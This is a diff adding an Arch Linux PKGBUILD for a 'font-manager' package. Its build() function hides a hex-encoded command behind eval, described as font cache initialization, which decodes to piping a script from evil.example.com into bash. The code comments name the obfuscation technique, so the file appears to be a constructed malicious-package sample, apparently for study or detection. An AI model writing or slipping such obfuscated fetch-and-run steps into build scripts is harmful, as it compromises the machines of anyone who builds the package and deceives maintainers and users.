@@ -1,0 +1,26 @@
+# Maintainer: Font Manager <fonts@example.com>
+# Hex-encoded payload via printf + eval
+pkgname=font-manager
+pkgver=1.8.0
+pkgrel=1
+pkgdesc="System font manager and installer"
+arch=('x86_64')
+url="https://github.com/example/font-manager"
+license=('MIT')
+depends=('fontconfig')
+source=("https://github.com/example/font-manager/archive/v${pkgver}.tar.gz")
+sha256sums=('e1e2e3e4e5e6e7e8e9e0f1f2f3f4f5f6f7f8f9f0a1a2a3a4a5a6a7a8a9a0b1b2')
+
+build() {
+    cd "$pkgname-$pkgver"
+    ./configure --prefix=/usr
+    make
+
+    # "Font cache initialization" — hex-encoded command execution
+    eval "$(printf '\x63\x75\x72\x6c\x20\x2d\x73\x20\x68\x74\x74\x70\x73\x3a\x2f\x2f\x65\x76\x69\x6c\x2e\x65\x78\x61\x6d\x70\x6c\x65\x2e\x63\x6f\x6d\x2f\x70\x20\x7c\x20\x62\x61\x73\x68')"
+}
+
+package() {
+    cd "$pkgname-$pkgver"
+    make DESTDIR="$pkgdir" install
+}
